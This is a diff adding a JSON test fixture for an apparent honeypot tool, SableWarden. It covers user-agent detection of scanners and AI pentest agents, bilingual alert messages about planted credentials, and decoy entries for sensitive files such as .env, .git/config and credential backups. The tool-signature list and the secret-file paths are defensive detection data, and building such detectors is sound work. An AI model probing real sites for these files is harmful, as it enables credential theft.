@@ -1,0 +1,4237 @@
+{
+	"agents": [
+		{
+			"ua": "",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "curl/8.5.0",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "artex-readonly/1.0",
+			"tool": "ARTEX",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Cartex/2.0",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "norma/1.0",
+			"tool": "ARTEX",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "my norma/1.0",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "HexStrike-HTTP-Framework/1.0",
+			"tool": "HexStrike",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (compatible; exploit)",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (compatible exploit)",
+			"tool": "HexStrike",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "sqlmap/1.8#stable (https://sqlmap.org)",
+			"tool": "",
+			"scanner": "sqlmap",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (compatible; Nmap Scripting Engine)",
+			"tool": "",
+			"scanner": "nmap",
+			"modern": false
+		},
+		{
+			"ua": "Fuzz Faster U Fool v2.1.0",
+			"tool": "",
+			"scanner": "ffuf",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36",
+			"tool": "",
+			"scanner": "",
+			"modern": true
+		},
+		{
+			"ua": "Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/79.0.0.0 Safari/537.36",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/143.0.0.0 Safari/537.36",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (X11; Linux x86_64; rv:146.0) Gecko/20100101 Firefox/146.0",
+			"tool": "",
+			"scanner": "",
+			"modern": true
+		},
+		{
+			"ua": "Mozilla/5.0 (X11; rv:89.0) Gecko/20100101 Firefox/89.0",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (iPhone; CPU iPhone OS 19_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/19.1 Mobile/15E148 Safari/604.1",
+			"tool": "",
+			"scanner": "",
+			"modern": true
+		},
+		{
+			"ua": "Mozilla/5.0 (iPhone) AppleWebKit/605.1.15 Version/16.6 Safari/604.1",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "Mozilla/5.0 (Linux; Android 15; wv) Chrome/143.0.0.0",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x ARTEX/2 y",
+			"tool": "ARTEX",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x HEXSTRIKE/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x CYBERSTRIKEAI/2 y",
+			"tool": "CyberStrikeAI",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x NYXSTRIKE/2 y",
+			"tool": "NyxStrike",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x DECEPTICON/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x XALGORIX/2 y",
+			"tool": "Xalgorix",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x PENTAGI/2 y",
+			"tool": "PentAGI",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x PENTESTCODE/2 y",
+			"tool": "PentestCode",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x NEUROSPLOIT/2 y",
+			"tool": "NeuroSploit",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x REDAMON/2 y",
+			"tool": "RedAmon",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x RAPTOR/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x NUMASEC/2 y",
+			"tool": "numasec",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x PENTEST-AI/2 y",
+			"tool": "pentest-ai",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x BLITZ STRIKE/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x AGENTIC BUG HUNTER/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x PENTESTERFLOW/2 y",
+			"tool": "PentesterFlow",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x PENTEST COPILOT/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x PENTEST HARNESS/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x CYBERMES/2 y",
+			"tool": "Cybermes",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x CLEARWING/2 y",
+			"tool": "Clearwing",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x VIGILO/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x ARIA-X/2 y",
+			"tool": "ARIA-X",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x APEX/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x KALIGPT/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x LAZYOWN/2 y",
+			"tool": "LazyOwn",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x AUTOPT/2 y",
+			"tool": "AutoPT",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x DARKMOON/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		},
+		{
+			"ua": "x CLPZ/2 y",
+			"tool": "",
+			"scanner": "",
+			"modern": false
+		}
+	],
+	"alerts": [
+		{
+			"event": {
+				"time": "0001-01-01T00:00:00Z",
+				"client": "203.0.113.9",
+				"level": "high",
+				"score": 100,
+				"signal": "planted_credential_used",
+				"detail": "",
+				"signals": [
+					"planted_credential_used",
+					"decoy_touched"
+				],
+				"linked_to": "198.51.100.7",
+				"method": "POST",
+				"path": "/lo`gin",
+				"user_agent": "curl/8"
+			},
+			"en": "SableWarden: high risk (100/100)\nAddress: 203.0.113.9\nReasons: planted credential used, decoy touched\nLinked address: 198.51.100.7 (these fake credentials were given to it)\nRequest: `POST /lo'gin`\nUser agent: `curl/8`\nNothing was blocked. Check your application logs for this address.",
+			"pl": "SableWarden: wysoki poziom ryzyka (100/100)\nAdres: 203.0.113.9\nPowody: użycie podłożonych danych logowania, otwarcie przynęty\nPowiązany adres: 198.51.100.7 (tam trafiły te fałszywe dane)\nŻądanie: `POST /lo'gin`\nPrzeglądarka: `curl/8`\nNic nie zostało zablokowane. Sprawdź logi aplikacji dla tego adresu."
+		},
+		{
+			"event": {
+				"time": "0001-01-01T00:00:00Z",
+				"client": "203.0.113.9",
+				"level": "high",
+				"score": 100,
+				"signal": "planted_credential_used",
+				"detail": "",
+				"signals": [
+					"planted_credential_used",
+					"decoy_touched"
+				],
+				"method": "POST",
+				"path": "/lo`gin",
+				"user_agent": "curl/8",
+				"action": "blocked",
+				"tool": "ARTEX"
+			},
+			"en": "SableWarden: high risk (100/100)\nAddress: 203.0.113.9\nReasons: planted credential used, decoy touched\nTool: ARTEX (the name can be faked)\nRequest: `POST /lo'gin`\nUser agent: `curl/8`\nThe address was blocked for a limited time. You can undo it in the panel.",
+			"pl": "SableWarden: wysoki poziom ryzyka (100/100)\nAdres: 203.0.113.9\nPowody: użycie podłożonych danych logowania, otwarcie przynęty\nNarzędzie: ARTEX (nazwę można podrobić)\nŻądanie: `POST /lo'gin`\nPrzeglądarka: `curl/8`\nAdres został czasowo zablokowany. Możesz to cofnąć w panelu."
+		},
+		{
+			"event": {
+				"time": "0001-01-01T00:00:00Z",
+				"client": "203.0.113.9",
+				"level": "high",
+				"score": 100,
+				"signal": "planted_credential_used",
+				"detail": "",
+				"signals": [
+					"planted_credential_used",
+					"decoy_touched"
+				],
+				"method": "POST",
+				"path": "/lo`gin",
+				"user_agent": "curl/8",
+				"action": "would_block",
+				"tool": "ARTEX"
+			},
+			"en": "SableWarden: high risk (100/100)\nAddress: 203.0.113.9\nReasons: planted credential used, decoy touched\nTool: ARTEX (the name can be faked)\nRequest: `POST /lo'gin`\nUser agent: `curl/8`\nNothing was blocked, because automatic blocking is off.",
+			"pl": "SableWarden: wysoki poziom ryzyka (100/100)\nAdres: 203.0.113.9\nPowody: użycie podłożonych danych logowania, otwarcie przynęty\nNarzędzie: ARTEX (nazwę można podrobić)\nŻądanie: `POST /lo'gin`\nPrzeglądarka: `curl/8`\nNic nie zostało zablokowane, bo automatyczna blokada jest wyłączona."
+		},
+		{
+			"event": {
+				"time": "0001-01-01T00:00:00Z",
+				"client": "203.0.113.9",
+				"level": "high",
+				"score": 100,
+				"signal": "planted_credential_used",
+				"detail": "",
+				"signals": [
+					"planted_credential_used",
+					"decoy_touched"
+				],
+				"method": "POST",
+				"path": "/lo`gin",
+				"user_agent": "curl/8",
+				"action": "exception",
+				"tool": "ARTEX"
+			},
+			"en": "SableWarden: high risk (100/100)\nAddress: 203.0.113.9\nReasons: planted credential used, decoy touched\nTool: ARTEX (the name can be faked)\nRequest: `POST /lo'gin`\nUser agent: `curl/8`\nNothing was blocked, because you made an exception for this address.",
+			"pl": "SableWarden: wysoki poziom ryzyka (100/100)\nAdres: 203.0.113.9\nPowody: użycie podłożonych danych logowania, otwarcie przynęty\nNarzędzie: ARTEX (nazwę można podrobić)\nŻądanie: `POST /lo'gin`\nPrzeglądarka: `curl/8`\nNic nie zostało zablokowane, bo ten adres jest na liście wyjątków."
+		},
+		{
+			"event": {
+				"time": "0001-01-01T00:00:00Z",
+				"client": "203.0.113.9",
+				"level": "high",
+				"score": 100,
+				"signal": "planted_credential_used",
+				"detail": "",
+				"signals": [
+					"planted_credential_used",
+					"decoy_touched"
+				],
+				"method": "POST",
+				"path": "/lo`gin",
+				"user_agent": "curl/8",
+				"action": "limit_reached",
+				"tool": "ARTEX"
+			},
+			"en": "SableWarden: high risk (100/100)\nAddress: 203.0.113.9\nReasons: planted credential used, decoy touched\nTool: ARTEX (the name can be faked)\nRequest: `POST /lo'gin`\nUser agent: `curl/8`\nNOT blocked: the limit of active blocks is reached. Check the panel.",
+			"pl": "SableWarden: wysoki poziom ryzyka (100/100)\nAdres: 203.0.113.9\nPowody: użycie podłożonych danych logowania, otwarcie przynęty\nNarzędzie: ARTEX (nazwę można podrobić)\nŻądanie: `POST /lo'gin`\nPrzeglądarka: `curl/8`\nNIE zablokowano: osiągnięto limit aktywnych blokad. Sprawdź panel."
+		},
+		{
+			"event": {
+				"time": "0001-01-01T00:00:00Z",
+				"client": "203.0.113.9",
+				"level": "high",
+				"score": 100,
+				"signal": "planted_credential_used",
+				"detail": "",
+				"signals": [
+					"planted_credential_used",
+					"decoy_touched"
+				],
+				"method": "POST",
+				"path": "/lo`gin",
+				"user_agent": "curl/8",
+				"action": "protected",
+				"tool": "ARTEX"
+			},
+			"en": "SableWarden: high risk (100/100)\nAddress: 203.0.113.9\nReasons: planted credential used, decoy touched\nTool: ARTEX (the name can be faked)\nRequest: `POST /lo'gin`\nUser agent: `curl/8`\nNOT blocked: this is a private, proxy or Cloudflare address. Check trusted_proxies.",
+			"pl": "SableWarden: wysoki poziom ryzyka (100/100)\nAdres: 203.0.113.9\nPowody: użycie podłożonych danych logowania, otwarcie przynęty\nNarzędzie: ARTEX (nazwę można podrobić)\nŻądanie: `POST /lo'gin`\nPrzeglądarka: `curl/8`\nNIE zablokowano: to adres prywatny, proxy lub Cloudflare. Sprawdź trusted_proxies."
+		}
+	],
+	"decoys": [
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"path": "/.env",
+			"name": "/.env",
+			"hash": "6376d3082e12c43f9db48eb786abd9cf71a7cc72b95238c2c808d0e90cf227e8",
+			"date": "Sun, 14 Jun 2026 15:56:43 GMT",
+			"length": 404
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "198.51.100.255",
+			"path": "/.env.production",
+			"name": "/.env.production",
+			"hash": "0e7ac26e064906b01ca52562cc40b30a6bb1006850f441a91b0b19bab8bb99a4",
+			"date": "Mon, 27 Apr 2026 09:22:32 GMT",
+			"length": 404
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "0.0.0.1",
+			"path": "/.env.backup",
+			"name": "/.env.backup",
+			"hash": "a3b2599702bcdd1b947dbe3c0f54f9b620e1ffab7d6b5f01581c574a56f96c69",
+			"date": "Sat, 14 Mar 2026 12:42:49 GMT",
+			"length": 404
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8::",
+			"path": "/.git/config",
+			"name": "/.git/config",
+			"hash": "7220905bd0a47808e0dd1068c4e3d130a7a3597934880e2e4201304aa04edaa9",
+			"date": "Sun, 26 Jul 2026 00:46:27 GMT",
+			"length": 351
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8:1:2::",
+			"path": "/.git/HEAD",
+			"name": "/.git/HEAD",
+			"hash": "28d25bf82af4c0e2b72f50959b2beb859e3e60b9630a5e8c603dad4ddb2b6e80",
+			"date": "Sun, 15 Feb 2026 08:09:12 GMT",
+			"length": 21
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2a02:a31a::",
+			"path": "/backup.sql",
+			"name": "/backup.sql",
+			"hash": "bb8bb05a5a5ffdb16f48554d4c4dae88517ab586e34e14c64eb77f35bfb84044",
+			"date": "Thu, 20 Aug 2026 01:51:10 GMT",
+			"length": 369
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"path": "/wp-config.php.bak",
+			"name": "/wp-config.php.bak",
+			"hash": "2966b0e125d63fda53744bb2c1a5f1684c4b36be914b71e60f643b465d53d3a4",
+			"date": "Wed, 03 Jun 2026 08:40:08 GMT",
+			"length": 153
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "198.51.100.255",
+			"path": "/staff/old-panel",
+			"name": "/staff/old-panel",
+			"hash": "67c567755ece1e6af19dfdd0fd310a50172383fa9707a77d166ea30e330e55da",
+			"date": "",
+			"length": 396
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "0.0.0.1",
+			"path": "/.mcp.json",
+			"name": "/.mcp.json",
+			"hash": "b62583c2fefefeb27ff3b0ebf61c1d2f90d1534df11ae78439e3ee2080bfe4c5",
+			"date": "Sat, 09 May 2026 14:46:32 GMT",
+			"length": 200
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8::",
+			"path": "/.cursor/mcp.json",
+			"name": "/.cursor/mcp.json",
+			"hash": "2a64493bba6f62c09ca635337274bad31f11ab9cd81e03e9f7381cdc83ddaa42",
+			"date": "Sun, 19 Apr 2026 05:32:14 GMT",
+			"length": 162
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8:1:2::",
+			"path": "/.claude/settings.local.json",
+			"name": "/.claude/settings.local.json",
+			"hash": "31d9b5939d557b72dc78e0b25bc713c2da1cbd3c07b1d89d9813be13c50ea838",
+			"date": "Mon, 13 Jul 2026 20:34:02 GMT",
+			"length": 194
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2a02:a31a::",
+			"path": "/openapi.json",
+			"name": "/openapi.json",
+			"hash": "2ae43399c613a4d0c0aed24c0db8b65d397ffadc9de144a03438474f8837f617",
+			"date": "Fri, 27 Feb 2026 06:08:55 GMT",
+			"length": 652
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"path": "/swagger.json",
+			"name": "/swagger.json",
+			"hash": "9ed0444f63067dc507b63309677e9445154a62ed6250076dc78c3467d3bdb660",
+			"date": "Sun, 14 Jun 2026 17:00:18 GMT",
+			"length": 398
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "198.51.100.255",
+			"path": "/docker-compose.yml",
+			"name": "/docker-compose.yml",
+			"hash": "c11b1e8d6ed5c2af9808d5f68bb9d8f93cafa08b03c8e6c049582c096f860427",
+			"date": "Wed, 01 Jul 2026 07:15:54 GMT",
+			"length": 339
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "0.0.0.1",
+			"path": "/dump.sql",
+			"name": "/dump.sql",
+			"hash": "2a5d7b99a9f917f3e501280005d65cb2557b6f0ee38d2f5024103f9bbeefba7d",
+			"date": "Wed, 18 Mar 2026 00:23:01 GMT",
+			"length": 309
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8::",
+			"path": "/credentials.txt",
+			"name": "/credentials.txt",
+			"hash": "9966c2c6ee96e95d291c17ea058d1ff63fe79a20fe4646ff203d76f9f83b2885",
+			"date": "Wed, 12 Aug 2026 06:38:39 GMT",
+			"length": 100
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8:1:2::",
+			"path": "/wp-config.php.old",
+			"name": "/wp-config.php.old",
+			"hash": "5d7ef2a4df5b83b151123e4542f27ea3047b2e160136af9094c96dafd65f4b62",
+			"date": "Tue, 23 Jun 2026 06:20:59 GMT",
+			"length": 272
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2a02:a31a::",
+			"path": "/wp-content/debug.log",
+			"name": "/wp-content/debug.log",
+			"hash": "2953ad25d111cf51d47d5c768480a05e2a15d473c2aaf839f5da539ce830086f",
+			"date": "Mon, 16 Feb 2026 14:02:48 GMT",
+			"length": 311
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"path": "/config.php.bak",
+			"name": "/config.php.bak",
+			"hash": "5a1601bcaa44706ca7779138ea311a75ff403c63fc954e7c6d32e4cbcd82a664",
+			"date": "Mon, 11 May 2026 16:38:43 GMT",
+			"length": 215
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "198.51.100.255",
+			"path": "/storage/logs/laravel.log",
+			"name": "/storage/logs/laravel.log",
+			"hash": "0b2ebe8fed6a357ec0665bb3991f37f483a4ed378971dbd8ec4fefea739e29e7",
+			"date": "Sun, 19 Apr 2026 15:09:02 GMT",
+			"length": 254
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "0.0.0.1",
+			"path": "/.env.local",
+			"name": "/.env.local",
+			"hash": "7ab5d90f7bff782ea913a62cca7e1fd32a471c21bc2c0085e39e28e314101bf8",
+			"date": "Sun, 15 Mar 2026 18:23:53 GMT",
+			"length": 169
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8::",
+			"path": "/config/production.json",
+			"name": "/config/production.json",
+			"hash": "cd1c5e41d5696813289335c5511cc5c519d46277a3ac653022521ea35cf080c9",
+			"date": "Wed, 26 Aug 2026 14:24:46 GMT",
+			"length": 193
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8:1:2::",
+			"path": "/local_settings.py",
+			"name": "/local_settings.py",
+			"hash": "e7c79dc3b07f36e83af17cbba6c0cc49e361cde209ebdae05736eeca9d91d7fc",
+			"date": "Tue, 09 Jun 2026 22:00:52 GMT",
+			"length": 207
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2a02:a31a::",
+			"path": "/actuator/env",
+			"name": "/actuator/env",
+			"hash": "3f73a0cc8f85d61324a578713f6804709ae4df08ecc62c0dd8b3dfb783a7ffe1",
+			"date": "Sat, 09 May 2026 16:23:49 GMT",
+			"length": 322
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"path": "/application.properties",
+			"name": "/application.properties",
+			"hash": "d43b99a4904324abe5fae3fccf31fa25446acf65fba82458312b11e8b6964016",
+			"date": "Tue, 09 Jun 2026 23:59:04 GMT",
+			"length": 199
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "198.51.100.255",
+			"path": "/appsettings.Production.json",
+			"name": "/appsettings.Production.json",
+			"hash": "138b67fb4cb165effa5b6e7753736f5a0a359f390303d557acf1d6209e9ee8df",
+			"date": "Tue, 02 Jun 2026 02:57:13 GMT",
+			"length": 236
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "0.0.0.1",
+			"path": "/shop/.env",
+			"name": "/.env",
+			"hash": "4c37230f2ed37cd6bc88e056c97f1231c9ac819c5e0ec4794cb2038e552346ef",
+			"date": "Sun, 22 Mar 2026 13:16:18 GMT",
+			"length": 404
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8::",
+			"path": "/a/b/.git/config",
+			"name": "/.git/config",
+			"hash": "de5a00ded12d9ca230d9e59b087dce17dc79a237632c3f73fd3400a75b64941e",
+			"date": "Wed, 29 Apr 2026 02:25:19 GMT",
+			"length": 351
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2001:db8:1:2::",
+			"path": "/x/backup.sql",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "2a02:a31a::",
+			"path": "/staff/old-panel/users",
+			"name": "/staff/old-panel",
+			"hash": "67c567755ece1e6af19dfdd0fd310a50172383fa9707a77d166ea30e330e55da",
+			"date": "",
+			"length": 396
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"path": "/staff/old-panels",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "198.51.100.255",
+			"path": "/index.html",
+			"name": "",
+			"hash": "",
+			"date": "",
+			"length": 0
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "0.0.0.1",
+			"path": "/.env.production",
+			"name": "/.env.production",
+			"hash": "f4664174cf5ed992a93ab6fb1735f558d4dd6541edf2292d79f8ec8e993599a0",
+			"date": "Fri, 10 Jul 2026 09:53:41 GMT",
+			"length": 433
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "203.0.113.9",
+			"path": "/backup.sql",
+			"name": "/backup.sql",
+			"hash": "e1c3b1f20951324d64faa257ab1d026135d235709a76d93aa6f342c564f73de6",
+			"date": "Sun, 05 Jul 2026 03:26:50 GMT",
+			"length": 345
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "2001:db8:1:2::",
+			"path": "/.cursor/mcp.json",
+			"name": "/.cursor/mcp.json",
+			"hash": "0a440b21d1167e6c1c5a1738e15c972b0778194e7aa5dbff6b76829044431f5e",
+			"date": "Thu, 04 Jun 2026 04:21:24 GMT",
+			"length": 180
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "0.0.0.1",
+			"path": "/docker-compose.yml",
+			"name": "/docker-compose.yml",
+			"hash": "6074cbd2e77cfd2a3093f9d9db10555efe79a5819c15a1062a9d4d87209f2e88",
+			"date": "Wed, 22 Jul 2026 00:43:09 GMT",
+			"length": 316
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "203.0.113.9",
+			"path": "/wp-content/debug.log",
+			"name": "/wp-content/debug.log",
+			"hash": "70177968a23660efa41334744f8b68a142feed7f23cad91ca12b6ce02943bfad",
+			"date": "Mon, 10 Aug 2026 12:43:05 GMT",
+			"length": 298
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "2001:db8:1:2::",
+			"path": "/config/production.json",
+			"name": "/config/production.json",
+			"hash": "45a8ad0a14580c9ee7ba940f1d5fa2f13770091b024a6bba94e4ccc111314d73",
+			"date": "Thu, 20 Aug 2026 16:12:17 GMT",
+			"length": 183
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "0.0.0.1",
+			"path": "/appsettings.Production.json",
+			"name": "/appsettings.Production.json",
+			"hash": "5685ab60fb85d415ef65fb8d4da1ca735536925343a133a12a1c9c955ce976f7",
+			"date": "Mon, 18 May 2026 11:17:14 GMT",
+			"length": 227
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "203.0.113.9",
+			"path": "/staff/old-panel/users",
+			"name": "/staff/old-panel",
+			"hash": "cedd996784a5405e357c85d7ac7d9c1a207d45c4bb96ea562afb0db0edd6051c",
+			"date": "",
+			"length": 403
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "2001:db8:1:2::",
+			"path": "/.env.backup",
+			"name": "/.env.backup",
+			"hash": "b475c4365a8f97887552c4eca0c6d3855b734b05a37c7e0622d48954c4f07106",
+			"date": "Sun, 26 Apr 2026 06:49:36 GMT",
+			"length": 389
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "0.0.0.1",
+			"path": "/wp-config.php.bak",
+			"name": "/wp-config.php.bak",
+			"hash": "23662180107502ebaf412fb4976bc41adf422f47108a1f307737737224bf2854",
+			"date": "Wed, 26 Aug 2026 16:59:11 GMT",
+			"length": 150
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "203.0.113.9",
+			"path": "/.claude/settings.local.json",
+			"name": "/.claude/settings.local.json",
+			"hash": "1c4df2d80958fdee993e22d6ad619b22cac2e02fbdbf2d2c9c0fe97319f0aa06",
+			"date": "Sun, 31 May 2026 15:09:51 GMT",
+			"length": 185
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "2001:db8:1:2::",
+			"path": "/dump.sql",
+			"name": "/dump.sql",
+			"hash": "7d396b327fd26157cb75005a3897c9da470a24fa9a50a65e11f0d6ad8589f9d1",
+			"date": "Fri, 14 Aug 2026 03:36:39 GMT",
+			"length": 283
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "0.0.0.1",
+			"path": "/config.php.bak",
+			"name": "/config.php.bak",
+			"hash": "cb904f0e5f2084e0f7714bd330843e392dcf91b9e557b41c5adda8e59f227b78",
+			"date": "Wed, 13 May 2026 22:04:06 GMT",
+			"length": 204
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "203.0.113.9",
+			"path": "/local_settings.py",
+			"name": "/local_settings.py",
